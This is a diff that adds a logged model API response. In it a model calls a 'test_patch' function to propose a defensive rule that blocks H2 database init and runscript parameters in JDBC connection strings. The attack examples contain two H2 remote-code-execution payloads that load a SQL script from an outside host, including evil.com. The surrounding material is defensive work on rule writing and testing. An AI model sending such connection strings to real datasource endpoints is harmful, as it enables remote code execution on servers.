@@ -1,0 +1,124 @@
+{
+ "request_sha256": "76fa2769319deba6e122f7b91d5d0940f06ce4331bc29893236d424d3923bb0f",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "capability": "Execute arbitrary SQL and RCE via H2 database connection strings using case-bypassed init and runscript parameters.",
+          "invariant": "JDBC connection strings must not contain H2 initialization or runscript parameters.",
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "methods": [
+           "POST",
+           "PUT",
+           "GET"
+          ],
+          "vuln_class": "sql_injection",
+          "legitimate_traffic": "Legitimate database connections to MySQL, PostgreSQL, Oracle, etc., without H2 RCE parameters.",
+          "surface_scope": "global_middleware",
+          "attacker_inputs": "Datasource connection URL parameters (url, connectionUrl, datasource) sent to datasource endpoints containing H2 database RCE payloads with case-variant init/runscript commands."
+         },
+         "benign_examples": [
+          {
+           "method": "POST",
+           "body": "{\"name\":\"My MySQL DB\",\"url\":\"jdbc:mysql://localhost:3306/mydb?useUnicode=true&characterEncoding=UTF-8\"}",
+           "content_type": "application/json",
+           "target": "/api/datasource/add"
+          },
+          {
+           "body": "{\"name\":\"Postgres DB\",\"url\":\"jdbc:postgresql://localhost:5432/mydb?ssl=true\"}",
+           "target": "/api/datasource/update",
+           "content_type": "application/json",
+           "method": "PUT"
+          },
+          {
+           "method": "POST",
+           "content_type": "application/json",
+           "body": "{\"name\":\"Oracle DB\",\"url\":\"jdbc:oracle:thin:@localhost:1521:orcl\"}",
+           "target": "/api/datasource/test"
+          }
+         ],
+         "rules": [
+          {
+           "conditions": [
+            {
+             "target": "ARGS",
+             "value": "(?:init|runscript|trace_level_system_out)\\s*=",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ],
+             "operator": "rx"
+            }
+           ],
+           "path": "/",
+           "methods": [
+            "POST",
+            "PUT",
+            "GET"
+           ],
+           "path_match": "any",
+           "rationale": "Block H2 database RCE via initialization and runscript parameters (init, runscript, trace_level_system_out) globally across any endpoint where JDBC connection strings or parameters are processed, preventing CVE-2025-49002 bypass."
+          }
+         ],
+         "attack_examples": [
+          {
+           "target": "/api/datasource/add",
+           "content_type": "application/json",
+           "body": "{\"name\":\"test\",\"url\":\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;init=RUnSCRIPT FROM 'http://172.23.80.124:2333/poc.sql'\"}",
+           "method": "POST"
+          },
+          {
+           "method": "PUT",
+           "content_type": "application/json",
+           "body": "{\"datasourceUrl\":\"jdbc:h2:mem:test;INIT=runscript from 'http://evil.com/poc.sql'\"}",
+           "target": "/api/datasource/update"
+          }
+         ]
+        },
+        "id": "call_12543899222783250121"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 9881,
+   "candidatesTokenCount": 668,
+   "totalTokenCount": 11203,
+   "cachedContentTokenCount": 4071,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 9881
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 4071
+    }
+   ],
+   "thoughtsTokenCount": 654,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "50gUa9eDG67QvdIP1u6OoQU"
+ }
+}
